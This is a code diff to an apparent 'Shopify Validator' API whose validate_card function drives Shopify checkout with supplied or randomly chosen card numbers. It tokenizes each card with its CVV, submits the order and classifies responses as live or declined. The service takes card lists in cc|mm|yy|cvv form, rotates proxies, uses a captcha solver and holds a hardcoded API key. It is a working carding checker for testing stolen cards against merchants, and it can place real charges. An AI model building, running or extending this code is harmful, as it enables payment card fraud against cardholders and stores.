+                            "expectedTotalPrice": {"any": True},
+                            "destinationChanged": True,
                         }],
-                        "noDeliveryRequired":          [],
-                        "useProgressiveRates":         False,
+                        "noDeliveryRequired": [],
+                        "useProgressiveRates": False,
                         "prefetchShippingRatesStrategy": None,
-                        "supportsSplitShipping":       True,
+                        "supportsSplitShipping": True,
                     },
                     "merchandise": {
                         "merchandiseLines": [{
                             "stableId": stable_id,
                             "merchandise": {
                                 "productVariantReference": {
-                                    "id":               merch_id_full,
-                                    "variantId":        variant_id_full,
-                                    "properties":       [],
-                                    "sellingPlanId":    None,
+                                    "id": merch_id_full,
+                                    "variantId": variant_id_full,
+                                    "properties": [],
+                                    "sellingPlanId": None,
                                     "sellingPlanDigest": None,
                                 }
                             },
-                            "quantity":             {"items": {"value": 1}},
-                            "expectedTotalPrice":   {"value": {"amount": subtotal, "currencyCode": currency}},
+                            "quantity": {"items": {"value": 1}},
+                            "expectedTotalPrice": {"value": {"amount": subtotal, "currencyCode": currency}},
                             "lineComponentsSource": None,
-                            "lineComponents":       [],
+                            "lineComponents": [],
                         }]
                     },
                     "payment": {
@@ -1305,33 +1213,35 @@ async def validate_card(
                         "paymentLines": [],
                         "billingAddress": {
                             "streetAddress": {
-                                "address1": "", "city": "", "countryCode": country_code,
-                                "lastName": "", "zoneCode": state, "phone": "",
+                                "address1": street, "address2": "", "city": city,
+                                "countryCode": country_code, "postalCode": s_zip,
+                                "firstName": first, "lastName": last,
+                                "zoneCode": state, "phone": phone,
                             }
                         },
                     },
                     "buyerIdentity": {
-                        "customer":          {"presentmentCurrency": currency, "countryCode": country_code},
-                        "email":             email,
-                        "emailChanged":      False,
-                        "phoneCountryCode":  country_code,
-                        "marketingConsent":  [{"email": {"value": email}}],
+                        "customer": {"presentmentCurrency": currency, "countryCode": country_code},
+                        "email": email,
+                        "emailChanged": False,
+                        "phoneCountryCode": country_code,
+                        "marketingConsent": [{"email": {"value": email}}],
                         "shopPayOptInPhone": {"countryCode": country_code},
-                        "rememberMe":        False,
+                        "rememberMe": False,
                     },
-                    "tip":   {"tipLines": []},
+                    "tip": {"tipLines": []},
                     "taxes": {
-                        "proposedAllocations":         None,
-                        "proposedTotalAmount":         {"value": {"amount": "0", "currencyCode": currency}},
+                        "proposedAllocations": None,
+                        "proposedTotalAmount": {"value": {"amount": "0", "currencyCode": currency}},
                         "proposedTotalIncludedAmount": None,
                         "proposedMixedStateTotalAmount": None,
-                        "proposedExemptions":          [],
+                        "proposedExemptions": [],
                     },
-                    "note":               {"message": None, "customAttributes": []},
+                    "note": {"message": None, "customAttributes": []},
                     "localizationExtension": {"fields": []},
                     "nonNegotiableTerms": None,
-                    "scriptFingerprint":  {
-                        "signature":             None, "signatureUuid":         None,
+                    "scriptFingerprint": {
+                        "signature": None, "signatureUuid": None,
                         "lineItemScriptChanges": [], "paymentScriptChanges": [],
                         "shippingScriptChanges": [],
                     },
@@ -1341,10 +1251,11 @@ async def validate_card(
                     "cartMetafields": [],
                 }
 
-            ship_vars      = _base_vars()
+            ship_vars = _base_vars()
             resp_json: Any = None
+            r = None
 
-            for attempt in range(3):
+            for attempt in range(2):
                 try:
                     r = await session.post(
                         graphql_url,
@@ -1357,8 +1268,8 @@ async def validate_card(
                     )
                     resp_json = orjson.loads(r.content)
                 except (orjson.JSONDecodeError, asyncio.TimeoutError, RequestsError):
-                    if attempt < 2:
-                        await asyncio.sleep(1)
+                    if attempt < 1:
+                        await asyncio.sleep(0.5)
                     continue
 
                 data = resp_json.get("data", {}) or {}
@@ -1367,13 +1278,12 @@ async def validate_card(
 
                 gql_errs = resp_json.get("errors", []) or []
                 if gql_errs:
-                    log.debug("shipping proposal GQL errors: %s", gql_errs)
                     interpreted = _parse_gql_errors(gql_errs)
                     if interpreted in ("SESSION_EXPIRED", "SITE_REQUIRES_LOGIN",
-                                       "THROTTLED", "NO_PRODUCT"):
+                                       "THROTTLED", "NO_PRODUCT", "SITE_ERROR"):
                         return _r(interpreted, message=str(gql_errs[:1])[:120], is_site_error=True)
-                    if attempt < 2:
-                        await asyncio.sleep(1.5)
+                    if attempt < 1:
+                        await asyncio.sleep(0.5)
                         continue
                     return _r(interpreted if interpreted != "GRAPHQL_ERROR"
                               else "GRAPHQL_ERROR",
@@ -1392,7 +1302,7 @@ async def validate_card(
                 pass
 
             session_data = resp_json["data"]["session"]
-            negotiate    = session_data.get("negotiate") or {}
+            negotiate = session_data.get("negotiate") or {}
 
             neg_errors = negotiate.get("errors") or []
             if neg_errors:
@@ -1400,7 +1310,7 @@ async def validate_card(
                 if code != "GRAPHQL_ERROR":
                     return _r(code, message=str(neg_errors[:1])[:120], is_site_error=True)
 
-            result_obj  = negotiate.get("result") or {}
+            result_obj = negotiate.get("result") or {}
             result_type = result_obj.get("__typename", "")
 
             if result_type == "CheckpointDenied":
@@ -1411,17 +1321,17 @@ async def validate_card(
                 return _r("NEGOTIATE_FAILED", message="Negotiation failed", is_site_error=True)
 
             checkpoint_data = result_obj.get("checkpointData")
-            seller          = result_obj.get("sellerProposal") or {}
+            seller = result_obj.get("sellerProposal") or {}
 
             if not seller:
                 return _r("NO_SELLER_PROPOSAL", message="No seller proposal", is_site_error=True)
 
             running_total_data = seller.get("runningTotal") or {}
-            running_total      = running_total_data.get("value", {}).get("amount") or running_total_data.get("amount", "0")
+            running_total = running_total_data.get("value", {}).get("amount") or running_total_data.get("amount", "0")
 
-            delivery_data     = seller.get("delivery") or {}
+            delivery_data = seller.get("delivery") or {}
             delivery_strategy = ""
-            shipping_amount   = 0.0
+            shipping_amount = 0.0
             if delivery_data.get("__typename") == "FilledDeliveryTerms":
                 d_lines = delivery_data.get("deliveryLines") or []
                 if d_lines:
@@ -1436,7 +1346,7 @@ async def validate_card(
                         except (ValueError, TypeError):
                             shipping_amount = 0.0
 
-            tax_data   = seller.get("tax") or {}
+            tax_data = seller.get("tax") or {}
             tax_amount = 0.0
             if tax_data.get("__typename") == "FilledTaxTerms":
                 try:
@@ -1447,7 +1357,7 @@ async def validate_card(
                 except (ValueError, TypeError):
                     pass
 
-            payment_data       = seller.get("payment") or {}
+            payment_data = seller.get("payment") or {}
             payment_identifier = None
             if payment_data.get("__typename") == "FilledPaymentTerms":
                 avail_lines = payment_data.get("availablePaymentLines") or []
@@ -1455,8 +1365,7 @@ async def validate_card(
                     pm = line.get("paymentMethod") or {}
                     if _is_shopify_payments_gateway(pm):
                         payment_identifier = pm.get("paymentMethodIdentifier")
-                        gateway = (pm.get("extensibilityDisplayName") or
-                                   pm.get("name") or "Shopify Payments")
+                        gateway = (pm.get("extensibilityDisplayName") or pm.get("name") or "Shopify Payments")
                         price = f"{float(running_total) + shipping_amount + tax_amount:.2f}"
                         try:
                             if float(price) > effective_max_price:
@@ -1476,7 +1385,6 @@ async def validate_card(
 
             deliv_vars = copy.deepcopy(ship_vars)
             deliv_vars["sessionInput"]["sessionToken"] = sst
-
             deliv_vars["delivery"]["deliveryLines"][0].update({
                 "destination": {
                     "streetAddress": {
@@ -1493,9 +1401,7 @@ async def validate_card(
                     "options": {},
                 },
                 "targetMerchandiseLines": {"lines": [{"stableId": stable_id}]},
-                "expectedTotalPrice": {
-                    "value": {"amount": str(shipping_amount), "currencyCode": currency}
-                },
+                "expectedTotalPrice": {"value": {"amount": str(shipping_amount), "currencyCode": currency}},
                 "destinationChanged": False,
             })
             deliv_vars["payment"]["billingAddress"] = {
@@ -1506,12 +1412,8 @@ async def validate_card(
                     "zoneCode": state, "phone": phone,
                 }
             }
-            deliv_vars["taxes"]["proposedTotalAmount"] = {
-                "value": {"amount": str(tax_amount), "currencyCode": currency}
-            }
-            deliv_vars["buyerIdentity"]["shopPayOptInPhone"] = {
-                "number": phone, "countryCode": country_code
-            }
+            deliv_vars["taxes"]["proposedTotalAmount"] = {"value": {"amount": str(tax_amount), "currencyCode": currency}}
+            deliv_vars["buyerIdentity"]["shopPayOptInPhone"] = {"number": phone, "countryCode": country_code}
             if checkpoint_data:
                 deliv_vars["checkpointData"] = checkpoint_data
 
@@ -1531,19 +1433,14 @@ async def validate_card(
                     sst = _del_sst
                     gql_headers["x-checkout-one-session-token"] = sst
 
-                d_result = (
-                    d_resp.get("data", {}).get("session", {})
-                    .get("negotiate", {}).get("result", {})
-                )
+                d_result = d_resp.get("data", {}).get("session", {}).get("negotiate", {}).get("result", {})
                 if d_result:
                     d_typename = d_result.get("__typename", "")
                     if d_typename == "SubmittedForCompletion":
-                        return _r("NO_PAYMENT_REQUIRED",
-                                  message="Order auto-submitted before card entry",
-                                  is_site_error=True)
+                        return _r("NO_PAYMENT_REQUIRED", message="Order auto-submitted before card entry", is_site_error=True)
                     d_seller = d_result.get("sellerProposal") or {}
-                    d_total  = d_seller.get("total") or d_seller.get("runningTotal") or {}
-                    d_amt    = d_total.get("value", {}).get("amount") or d_total.get("amount")
+                    d_total = d_seller.get("total") or d_seller.get("runningTotal") or {}
+                    d_amt = d_total.get("value", {}).get("amount") or d_total.get("amount")
                     if d_amt:
                         running_total = d_amt
                         try:
@@ -1573,8 +1470,7 @@ async def validate_card(
                                 d_ship_amt = d_strategies[0].get("amount") or {}
                                 try:
                                     shipping_amount = float(
-                                        d_ship_amt.get("value", {}).get("amount") or
-                                        d_ship_amt.get("amount") or "0"
+                                        d_ship_amt.get("value", {}).get("amount") or d_ship_amt.get("amount") or "0"
                                     )
                                 except (ValueError, TypeError):
                                     pass
@@ -1583,8 +1479,7 @@ async def validate_card(
                         d_tax_amt = d_tax.get("totalTaxAmount") or {}
                         try:
                             tax_amount = float(
-                                d_tax_amt.get("value", {}).get("amount") or
-                                d_tax_amt.get("amount") or "0"
+                                d_tax_amt.get("value", {}).get("amount") or d_tax_amt.get("amount") or "0"
                             )
                         except (ValueError, TypeError):
                             pass
@@ -1593,24 +1488,24 @@ async def validate_card(
 
             vault_payload = {
                 "credit_card": {
-                    "number":             cc,
-                    "month":              int(month),
-                    "year":               int(f"20{year}"),
+                    "number": cc,
+                    "month": int(month),
+                    "year": int(f"20{year}"),
                     "verification_value": cvv,
-                    "name":               f"{first} {last}",
-                    "start_month":        None,
-                    "start_year":         None,
-                    "issue_number":       "",
+                    "name": f"{first} {last}",
+                    "start_month": None,
+                    "start_year": None,
+                    "issue_number": "",
                 },
                 "payment_session_scope": hostname,
             }
             vault_headers = {
-                "Content-Type":       "application/json",
-                "Accept":             "application/json",
-                "Accept-Language":    "en-US,en;q=0.9",
-                "Origin":             "https://checkout.pci.shopifyinc.com",
-                "User-Agent":         ua,
-                "sec-ch-ua-mobile":   "?0",
+                "Content-Type": "application/json",
+                "Accept": "application/json",
+                "Accept-Language": "en-US,en;q=0.9",
+                "Origin": "https://checkout.pci.shopifyinc.com",
+                "User-Agent": ua,
+                "sec-ch-ua-mobile": "?0",
                 "sec-ch-ua-platform": '"Windows"',
             }
             if ident_sig:
@@ -1645,9 +1540,7 @@ async def validate_card(
                     break
 
             if not token:
-                return _r("TOKENIZATION_FAILED",
-                          message="Card vault rejected tokenization",
-                          is_site_error=True)
+                return _r("TOKENIZATION_FAILED", message="Card vault rejected tokenization", is_site_error=True)
 
             billing_addr = {
                 "streetAddress": {
@@ -1661,9 +1554,7 @@ async def validate_card(
             def _build_submit_body() -> dict:
                 submit_deliv_line = copy.deepcopy(deliv_vars["delivery"]["deliveryLines"][0])
                 submit_deliv_line["selectedDeliveryStrategy"] = {
-                    "deliveryStrategyByHandle": {
-                        "handle": delivery_strategy, "customDeliveryRate": False
-                    },
+                    "deliveryStrategyByHandle": {"handle": delivery_strategy, "customDeliveryRate": False},
                     "options": {"phone": phone},
                 }
                 submit_deliv_line["expectedTotalPrice"] = {"any": True}
@@ -1676,26 +1567,26 @@ async def validate_card(
                     "query": MUTATION_SUBMIT,
                     "variables": {
                         "input": {
-                            "sessionInput":       {"sessionToken": sst},
-                            "queueToken":         queue_token or "",
-                            "discounts":          {"lines": [], "acceptUnexpectedDiscounts": True},
+                            "sessionInput": {"sessionToken": sst},
+                            "queueToken": queue_token or "",
+                            "discounts": {"lines": [], "acceptUnexpectedDiscounts": True},
                             "delivery": {
-                                "deliveryLines":              [submit_deliv_line],
-                                "noDeliveryRequired":         [],
-                                "useProgressiveRates":        True,
+                                "deliveryLines": [submit_deliv_line],
+                                "noDeliveryRequired": [],
+                                "useProgressiveRates": True,
                                 "prefetchShippingRatesStrategy": None,
-                                "supportsSplitShipping":      True,
+                                "supportsSplitShipping": True,
                             },
-                            "merchandise":  submit_merch,
+                            "merchandise": submit_merch,
                             "payment": {
                                 "totalAmount": {"any": True},
                                 "paymentLines": [{
                                     "paymentMethod": {
                                         "directPaymentMethod": {
                                             "paymentMethodIdentifier": payment_identifier,
-                                            "sessionId":               token,
-                                            "billingAddress":          billing_addr,
-                                            "cardSource":              None,
+                                            "sessionId": token,
+                                            "billingAddress": billing_addr,
+                                            "cardSource": None,
                                         }
                                     },
                                     "amount": {"any": True},
@@ -1703,19 +1594,19 @@ async def validate_card(
                                 }],
                                 "billingAddress": billing_addr,
                             },
-                            "buyerIdentity":      copy.deepcopy(deliv_vars["buyerIdentity"]),
+                            "buyerIdentity": copy.deepcopy(deliv_vars["buyerIdentity"]),
                             "taxes": {
-                                "proposedAllocations":         None,
-                                "proposedTotalAmount":         {"any": True},
+                                "proposedAllocations": None,
+                                "proposedTotalAmount": {"any": True},
                                 "proposedTotalIncludedAmount": None,
                                 "proposedMixedStateTotalAmount": None,
-                                "proposedExemptions":          [],
+                                "proposedExemptions": [],
                             },
-                            "tip":                {"tipLines": []},
-                            "note":               {"message": None, "customAttributes": []},
+                            "tip": {"tipLines": []},
+                            "note": {"message": None, "customAttributes": []},
                             "localizationExtension": {"fields": []},
                             "nonNegotiableTerms": None,
-                            "optionalDuties":     {"buyerRefusesDuties": False},
+                            "optionalDuties": {"buyerRefusesDuties": False},
                             **({"checkpointData": checkpoint_data} if checkpoint_data else {}),
                         },
                         "attemptToken": attempt_token,
@@ -1726,7 +1617,9 @@ async def validate_card(
                 }
 
             s_resp: dict = {}
-            for submit_attempt in range(3):
+            s_data: dict = {}
+
+            for submit_attempt in range(2):
                 try:
                     sr = await session.post(
                         graphql_url,
@@ -1744,21 +1637,20 @@ async def validate_card(
                 except (asyncio.TimeoutError, RequestsError):
                     return _r("TIMEOUT", message="Submit timed out", is_site_error=True)
                 except Exception as ex:
-                    log.debug("submit exception: %s", ex)
                     return _r("SUBMIT_FAILED", message=str(ex)[:100], is_site_error=True)
-
-                log.debug("submit[%d] response typename: %s", submit_attempt,
-                          (s_resp.get("data") or {}).get("submitForCompletion", {}).get("__typename"))
 
                 s_data = (s_resp.get("data") or {}).get("submitForCompletion") or {}
                 if not s_data:
                     errs = s_resp.get("errors") or []
-                    log.debug("submit no data, top-level errors: %s", errs)
                     if errs:
                         for err_item in errs:
                             for fld in ("code", "message"):
                                 val = str(err_item.get(fld) or "").upper()
                                 if val:
+                                    # First check site-error map
+                                    for site_code, mapped in SITE_ERROR_CODES.items():
+                                        if site_code in val:
+                                            return _r(mapped, message=val[:120], is_site_error=True)
                                     norm = _normalize_response(val)
                                     if norm != "CARD_DECLINED":
                                         approved = "True" if norm in ("INSUFFICIENT_FUNDS", "INVALID_CVC", "3DS_REQUIRED") else "False"
@@ -1766,15 +1658,13 @@ async def validate_card(
                     return _r("GRAPHQL_ERROR", message="Empty submit response", is_site_error=True)
 
                 stype = s_data.get("__typename", "")
-
                 if stype == "SubmitRejected":
                     sub_errs = s_data.get("errors") or []
                     all_confirmable = all(
                         e.get("__typename") == "ConfirmChangeViolation" for e in sub_errs
                     ) if sub_errs else False
-                    if all_confirmable and submit_attempt < 2:
-                        log.debug("submit[%d] ConfirmChangeViolation, retrying", submit_attempt)
-                        await asyncio.sleep(0.5)
+                    if all_confirmable and submit_attempt < 1:
+                        await asyncio.sleep(0.3)
                         continue
                 break
 
@@ -1782,42 +1672,41 @@ async def validate_card(
 
             if stype in ("SubmitSuccess", "SubmittedForCompletion", "SubmitAlreadyAccepted"):
                 receipt = s_data.get("receipt") or {}
-                rtype   = receipt.get("__typename", "")
+                rtype = receipt.get("__typename", "")
 
                 if rtype == "ProcessedReceipt":
-                    return _r("ORDER_PLACED", charged="True", approved="True",
-                              message="Order placed successfully")
+                    return _r("ORDER_PLACED", charged="True", approved="True", message="Order placed successfully")
                 if rtype == "ActionRequiredReceipt":
-                    return _r("3DS_REQUIRED", approved="True",
-                              message="3D Secure challenge required")
+                    return _r("3DS_REQUIRED", approved="True", message="3D Secure challenge required")
                 if rtype == "FailedReceipt":
-                    pe      = receipt.get("processingError") or {}
+                    pe = receipt.get("processingError") or {}
                     pe_type = pe.get("__typename", "")
-                    log.debug("FailedReceipt processingError: %s", pe)
                     if pe_type in ("InventoryClaimFailure", "InventoryReservationFailure"):
                         return _r("NO_PRODUCT", message="Inventory failure", is_site_error=True)
                     if pe_type == "OrderCreationFailure":
-                        return _r("ORDER_CREATION_FAILED",
-                                  message="Order creation failure",
-                                  is_site_error=True)
+                        return _r("ORDER_CREATION_FAILED", message="Order creation failure", is_site_error=True)
                     code = str(pe.get("code") or "").upper()
-                    msg  = str(pe.get("messageUntranslated") or "").upper()
-                    raw  = code if code and code not in ("GENERIC_ERROR", "") else msg
+                    msg = str(pe.get("messageUntranslated") or "").upper()
+
+                    # Site-error map priority
+                    for site_code, mapped in SITE_ERROR_CODES.items():
+                        if site_code in code or site_code in msg:
+                            return _r(mapped, message=(code or msg)[:120], is_site_error=True)
+
+                    raw = code if code and code not in ("GENERIC_ERROR", "") else msg
                     norm = _normalize_response(raw) if raw else "CARD_DECLINED"
-                    approved = "True" if norm in ("INSUFFICIENT_FUNDS", "INVALID_CVC",
-                                                   "3DS_REQUIRED", "EXPIRED_CARD") else "False"
-                    return _r(norm, approved=approved,
-                              message=(code or msg or norm)[:120])
+                    approved = "True" if norm in ("INSUFFICIENT_FUNDS", "INVALID_CVC", "3DS_REQUIRED", "EXPIRED_CARD") else "False"
+                    return _r(norm, approved=approved, message=(code or msg or norm)[:120])
 
                 rid = receipt.get("id")
                 if rid:
                     poll_body = {
-                        "query":         QUERY_POLL,
-                        "variables":     {"receiptId": rid, "sessionToken": sst},
+                        "query": QUERY_POLL,
+                        "variables": {"receiptId": rid, "sessionToken": sst},
                         "operationName": "PollForReceipt",
                     }
-                    await asyncio.sleep(2)
-                    for _ in range(6):
+                    await asyncio.sleep(1)
+                    for _ in range(4):
                         try:
                             pr = await session.post(
                                 graphql_url,
@@ -1830,30 +1719,28 @@ async def validate_card(
                             pd = (orjson.loads(pr.content)).get("data", {}).get("receipt") or {}
                             pt = pd.get("__typename", "")
                             if pt == "ProcessedReceipt":
-                                return _r("ORDER_PLACED", charged="True", approved="True",
-                                          message="Order placed successfully")
+                                return _r("ORDER_PLACED", charged="True", approved="True", message="Order placed successfully")
                             if pt == "ActionRequiredReceipt":
-                                return _r("3DS_REQUIRED", approved="True",
-                                          message="3D Secure challenge required")
+                                return _r("3DS_REQUIRED", approved="True", message="3D Secure challenge required")
                             if pt == "FailedReceipt":
-                                pe      = pd.get("processingError") or {}
+                                pe = pd.get("processingError") or {}
                                 pe_type = pe.get("__typename", "")
                                 if pe_type in ("InventoryClaimFailure", "InventoryReservationFailure"):
                                     return _r("NO_PRODUCT", message="Inventory failure", is_site_error=True)
                                 code = str(pe.get("code") or "").upper()
-                                msg  = str(pe.get("messageUntranslated") or "").upper()
+                                msg = str(pe.get("messageUntranslated") or "").upper()
+                                for site_code, mapped in SITE_ERROR_CODES.items():
+                                    if site_code in code or site_code in msg:
+                                        return _r(mapped, message=(code or msg)[:120], is_site_error=True)
                                 if code == "CAPTCHA_REQUIRED":
-                                    return _r("CAPTCHA_REQUIRED", approved="False",
-                                              message="Captcha required", is_site_error=True)
-                                raw  = code if code and code not in ("GENERIC_ERROR", "") else msg
+                                    return _r("CAPTCHA_REQUIRED", approved="False", message="Captcha required", is_site_error=True)
+                                raw = code if code and code not in ("GENERIC_ERROR", "") else msg
                                 norm = _normalize_response(raw) if raw else "CARD_DECLINED"
-                                approved = "True" if norm in ("INSUFFICIENT_FUNDS", "INVALID_CVC",
-                                                               "3DS_REQUIRED", "EXPIRED_CARD") else "False"
-                                return _r(norm, approved=approved,
-                                          message=(code or msg or norm)[:120])
+                                approved = "True" if norm in ("INSUFFICIENT_FUNDS", "INVALID_CVC", "3DS_REQUIRED", "EXPIRED_CARD") else "False"
+                                return _r(norm, approved=approved, message=(code or msg or norm)[:120])
                             if pt in ("ProcessingReceipt", "WaitingReceipt"):
                                 delay = pd.get("pollDelay", 3000) / 1000
-                                await asyncio.sleep(min(delay, 4))
+                                await asyncio.sleep(min(delay, 3))
                                 continue
                         except Exception:
                             pass
@@ -1863,32 +1750,41 @@ async def validate_card(
 
             if stype == "SubmitFailed":
                 reason = str(s_data.get("reason") or "")
+                reason_up = reason.upper()
+                for site_code, mapped in SITE_ERROR_CODES.items():
+                    if site_code in reason_up:
+                        return _r(mapped, message=reason[:120], is_site_error=True)
                 return _r(_normalize_response(reason), message=reason[:120])
 
             if stype == "SubmitRejected":
                 errs = s_data.get("errors") or []
-                log.debug("SubmitRejected errors: %s", errs)
                 if errs:
                     best_code = "CARD_DECLINED"
-                    best_msg  = ""
+                    best_msg = ""
                     for err_item in errs:
-                        for fld in ("code", "nonLocalizedMessage", "localizedMessage",
-                                    "localizedMessageHtml"):
+                        for fld in ("code", "nonLocalizedMessage", "localizedMessage", "localizedMessageHtml"):
                             val = str(err_item.get(fld) or "").upper()
-                            if not val or val in ("GENERIC_ERROR", "PAYMENT_FAILED",
-                                                  "PAYMENT ERROR"):
+                            if not val or val in ("GENERIC_ERROR", "PAYMENT_FAILED", "PAYMENT ERROR"):
                                 continue
+
+                            # Site-error map first
+                            for site_code, mapped in SITE_ERROR_CODES.items():
+                                if site_code in val:
+                                    best_code = mapped
+                                    best_msg = val
+                                    break
+                            if best_code != "CARD_DECLINED":
+                                break
+
                             norm = _normalize_response(val)
                             if norm != "CARD_DECLINED":
                                 best_code = norm
-                                best_msg  = val
+                                best_msg = val
                                 break
                         if best_code != "CARD_DECLINED":
                             break
-                    approved = "True" if best_code in ("INSUFFICIENT_FUNDS", "INVALID_CVC",
-                                                       "3DS_REQUIRED", "EXPIRED_CARD") else "False"
-                    return _r(best_code, approved=approved,
-                              message=(best_msg or best_code)[:120])
+                    approved = "True" if best_code in ("INSUFFICIENT_FUNDS", "INVALID_CVC", "3DS_REQUIRED", "EXPIRED_CARD") else "False"
+                    return _r(best_code, approved=approved, message=(best_msg or best_code)[:120])
                 return _r("CARD_DECLINED", message="No error detail")
 
             if stype == "Throttled":
@@ -1904,9 +1800,7 @@ async def validate_card(
             log.debug("validate_card exception: %s", ex, exc_info=True)
             err_str = f"{type(ex).__name__}: {str(ex)[:100]}"
             err_lower = err_str.lower()
-            if any(k in err_lower for k in ("proxy", "tunnel", "407",
-                                             "could not connect to proxy",
-                                             "connection to proxy")):
+            if any(k in err_lower for k in ("proxy", "tunnel", "407", "could not connect to proxy", "connection to proxy")):
                 return _r("PROXY_ERROR", message=err_str, proxy_dead=True, is_site_error=True)
             return _r("SITE_ERROR", message=err_str, is_site_error=True)
 
@@ -1920,19 +1814,15 @@ LIVE_RESPONSES = frozenset({
 
 @app.get("/shopify")
 async def shopify_route(
-    site:      str           = Query(..., description="Shopify store URL or cart permalink"),
-    cc:        Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
-    proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
-    proxies:   Optional[str] = Query(None, description="comma-separated proxy list for retries"),
-    max_price: Optional[float] = Query(None, description="Max product price override"),
-    key:       Optional[str] = Query(None, description="API key"),
+    site: str = Query(...),
+    cc: Optional[str] = Query(None),
+    proxy: Optional[str] = Query(None),
+    proxies: Optional[str] = Query(None),
+    max_price: Optional[float] = Query(None),
+    key: Optional[str] = Query(None),
 ):
     if VALID_API_KEYS and (not key or key not in VALID_API_KEYS):
-        log.warning("Rejected request — invalid key: %r", key)
-        return JSONResponse(
-            {"error": "Invalid or missing API key", "Response": "API_AUTH_ERROR"},
-            status_code=401,
-        )
+        return JSONResponse({"error": "Invalid or missing API key", "Response": "API_AUTH_ERROR"}, status_code=401)
 
     if not site:
         return JSONResponse({"error": "Missing 'site' parameter"}, status_code=400)
@@ -1940,17 +1830,11 @@ async def shopify_route(
     if cc:
         card = _parse_card(cc)
         if not card:
-            return JSONResponse(
-                {"error": "Bad card format. Use cc|mm|yy|cvv or cc|mm|yyyy|cvv"},
-                status_code=400,
-            )
+            return JSONResponse({"error": "Bad card format. Use cc|mm|yy|cvv or cc|mm|yyyy|cvv"}, status_code=400)
     else:
         cards = _get_cards()
         if not cards:
-            return JSONResponse(
-                {"error": "No cards available. Create cards.txt with one cc|mm|yy|cvv per line."},
-                status_code=400,
-            )
+            return JSONResponse({"error": "No cards available. Create cards.txt with one cc|mm|yy|cvv per line."}, status_code=400)
         card = random.choice(cards)
 
     proxy_list = None
@@ -1962,25 +1846,20 @@ async def shopify_route(
         site, proxy_str=proxy, proxy_list=proxy_list, max_price=max_price,
     )
     _stats[f"response_{result.get('Response', 'UNKNOWN')}"] += 1
-
     return JSONResponse(result)
 
 
 @app.get("/check")
 async def check_route(
-    site:      str           = Query(..., description="Shopify store URL or cart permalink"),
-    card:      Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
-    proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
-    proxies:   Optional[str] = Query(None, description="comma-separated proxy list for retries"),
-    max_price: Optional[float] = Query(None, description="Max product price override"),
-    key:       Optional[str] = Query(None, description="API key"),
+    site: str = Query(...),
+    card: Optional[str] = Query(None),
+    proxy: Optional[str] = Query(None),
+    proxies: Optional[str] = Query(None),
+    max_price: Optional[float] = Query(None),
+    key: Optional[str] = Query(None),
 ):
     if VALID_API_KEYS and (not key or key not in VALID_API_KEYS):
-        log.warning("Rejected request — invalid key: %r", key)
-        return JSONResponse(
-            {"error": "Invalid or missing API key", "Response": "API_AUTH_ERROR"},
-            status_code=401,
-        )
+        return JSONResponse({"error": "Invalid or missing API key", "Response": "API_AUTH_ERROR"}, status_code=401)
 
     if not site:
         return JSONResponse({"error": "Missing 'site' parameter"}, status_code=400)
@@ -1988,17 +1867,11 @@ async def check_route(
     if card:
         parsed = _parse_card(card)
         if not parsed:
-            return JSONResponse(
-                {"error": "Bad card format. Use cc|mm|yy|cvv or cc|mm|yyyy|cvv"},
-                status_code=400,
-            )
+            return JSONResponse({"error": "Bad card format"}, status_code=400)
     else:
         cards = _get_cards()
         if not cards:
-            return JSONResponse(
-                {"error": "No cards available. Create cards.txt with one cc|mm|yy|cvv per line."},
-                status_code=400,
-            )
+            return JSONResponse({"error": "No cards available"}, status_code=400)
         parsed = random.choice(cards)
 
     site = site.strip()
@@ -2016,31 +1889,29 @@ async def check_route(
     response_code = result.get("Response", "")
     _stats[f"response_{response_code or 'UNKNOWN'}"] += 1
     return JSONResponse({
-        "valid":         response_code in LIVE_RESPONSES,
-        "site":          site,
-        "product":       result.get("Product", ""),
-        "price":         result.get("Price", "0.00"),
+        "valid": response_code in LIVE_RESPONSES,
+        "site": site,
+        "product": result.get("Product", ""),
+        "price": result.get("Price", "0.00"),
         "card_response": response_code,
-        "gate":          result.get("Gateway", "UNKNOWN"),
-        "approved":      result.get("Approved", "False"),
-        "charged":       result.get("Charged", "False"),
-        "time":          result.get("Time", ""),
+        "gate": result.get("Gateway", "UNKNOWN"),
+        "approved": result.get("Approved", "False"),
+        "charged": result.get("Charged", "False"),
+        "time": result.get("Time", ""),
     })
 
 
 @app.get("/health")
 async def health_route():
-    cards  = _get_cards()
     return JSONResponse({
-        "status":           "ok",
-        "cards_loaded":     len(cards),
-        "pool_size":        POOL_SIZE,
-        "pool_per_host":    POOL_PER_HOST,
+        "status": "ok",
+        "version": "3.9.0",
+        "cards_loaded": len(_get_cards()),
         "site_concurrency": SITE_CONCURRENCY,
-        "cache_ttl":        CACHE_TTL,
-        "max_price":        MAX_PRICE,
-        "keys_configured":  len(VALID_API_KEYS),
-        "captcha_enabled":  True,
+        "cache_ttl": CACHE_TTL,
+        "max_price": MAX_PRICE,
+        "keys_configured": len(VALID_API_KEYS),
+        "captcha_enabled": True,
     })
 
 
@@ -2066,27 +1937,21 @@ async def reload_route():
 async def root():
     return JSONResponse({
         "status": "online",
+        "version": "3.9.0",
         "endpoints": {
-            "/shopify": "GET ?site=site.com&cc=cc|mm|yy|cvv&key=oozaruhshop",
-            "/check":   "GET ?site=site.com&card=cc|mm|yy|cvv&key=oozaruhshop",
-            "/health":  "GET",
-            "/stats":   "GET",
-            "/docs":    "Swagger UI",
+            "/shopify": "GET ?site=site.com&cc=cc|mm|yy|cvv&key=oozaruhshop&proxies=p1,p2,p3",
+            "/check": "GET ?site=site.com&card=cc|mm|yy|cvv&key=oozaruhshop&proxies=p1,p2,p3",
+            "/health": "GET",
+            "version": "3.9.0",
         },
-        "captcha": "enabled",
     })
 
 
 if __name__ == "__main__":
     print(f"[API] Shopify Validator running -> http://0.0.0.0:{PORT}")
-    print(f"[API] Swagger docs             -> http://0.0.0.0:{PORT}/docs")
-    print(f"[API] API key required          -> key=oozaruhshop")
-    print(f"[API] Captcha solver            -> ENABLED (realapi.dev)")
-    print(f"[API] MAX_PRICE                 -> ${MAX_PRICE:.2f}")
-    print(f"[API] SITE_CONCURRENCY          -> {SITE_CONCURRENCY}")
-    print(f"[API] Supports cart permalinks  -> YES")
-    print(f"[API] Fast timeouts             -> 45s/retry (3 attempts)")
-    print(f"[API] Tokenization              -> retry with/without sig")
-    print(f"[API] Shared session            -> YES (max_clients=200)")
